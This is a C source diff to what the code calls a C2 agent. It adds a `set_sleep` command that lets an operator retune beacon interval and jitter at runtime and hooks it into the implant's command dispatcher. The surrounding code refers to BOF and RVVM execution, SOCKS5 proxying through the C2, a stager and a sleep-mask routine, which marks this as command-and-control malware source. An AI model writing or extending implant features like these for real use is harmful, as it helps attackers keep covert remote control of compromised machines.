@@ -646,6 +646,63 @@ static void execute_rv(c2_agent_session *s, c2_memfile *mem,
 
 /* Set when the C2 must learn a changed poll profile from a check-in. */
 static int *g_need_checkin;
+/* Live config, so a C2 command can retune beaconing without reconnecting. */
+static c2_agent_config *g_runtime_cfg;
+
+/* Parse a decimal profile value and enforce the same bounds the Go agent
+ * uses. Returns 0 on success, -1 on malformed or out-of-range input. */
+static int parse_sleep_value(const char *text, long min, long max, long *out) {
+  if (text == NULL || text[0] == '\0')
+    return -1;
+  char *end = NULL;
+  long value = strtol(text, &end, 10);
+  if (end == text || *end != '\0' || value < min || value > max)
+    return -1;
+  *out = value;
+  return 0;
+}
+
+/* `!set_sleep --interval <seconds> [--jitter <percent>]`: retune the beacon
+ * profile used by the check-in and sleep loops. Omitted fields keep their
+ * current values. */
+static void run_set_sleep(const c2_str_list *cmd, obuf *out) {
+  if (g_runtime_cfg == NULL) {
+    obuf_append_lit(out, "set_sleep: runtime config unavailable\n");
+    return;
+  }
+  char interval_text[32] = "";
+  char jitter_text[32] = "";
+  c2_cmd_pick_flag(cmd, "--interval", interval_text, sizeof(interval_text));
+  c2_cmd_pick_flag(cmd, "--jitter", jitter_text, sizeof(jitter_text));
+  int changed = 0;
+  long interval = g_runtime_cfg->poll_interval;
+  long jitter = g_runtime_cfg->jitter;
+  if (interval_text[0] != '\0') {
+    if (parse_sleep_value(interval_text, 1, 86400, &interval) != 0) {
+      obuf_append_lit(out, "set_sleep: interval must be 1-86400\n");
+      return;
+    }
+    changed = 1;
+  }
+  if (jitter_text[0] != '\0') {
+    if (parse_sleep_value(jitter_text, 0, 100, &jitter) != 0) {
+      obuf_append_lit(out, "set_sleep: jitter must be 0-100\n");
+      return;
+    }
+    changed = 1;
+  }
+  if (!changed) {
+    obuf_append_lit(
+        out, "usage: set_sleep --interval <1-86400> [--jitter <0-100>]\n");
+    return;
+  }
+  g_runtime_cfg->poll_interval = (int32_t)interval;
+  g_runtime_cfg->jitter = (int32_t)jitter;
+  if (g_need_checkin != NULL)
+    *g_need_checkin = 1;
+  obuf_printf(out, "beacon profile updated: interval=%lds jitter=%ld%%\n",
+              interval, jitter);
+}
 
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
 /* `!proxy_start --token <t> --target <host:port>`: the C2's SOCKS5 listener
@@ -990,6 +1047,8 @@ static void dispatch(const c2_msgtun *m, c2_agent_session *s, c2_memfile *mem,
     run_ls_dir(&m->cmd_slice, out);
   } else if (cmd_eq(name, "stat")) {
     run_stat(&m->cmd_slice, out);
+  } else if (cmd_eq(name, "set_sleep")) {
+    run_set_sleep(&m->cmd_slice, out);
 #if C2_AGENT_ENABLE_BOF || C2_AGENT_ENABLE_RVVM
   } else if (cmd_eq(name, "proxy_start")) {
     run_proxy_start(s, mem, &m->cmd_slice, out);
@@ -1157,6 +1216,7 @@ static int agent_run(void) {
     return 1;
   }
   cfg.magic_string = magic;
+  g_runtime_cfg = &cfg;
   /* The stager maps a mask entry point beside the agent; probe it
    * unconditionally. Non-stager launches fail validation and keep normal
    * sleep behavior. */
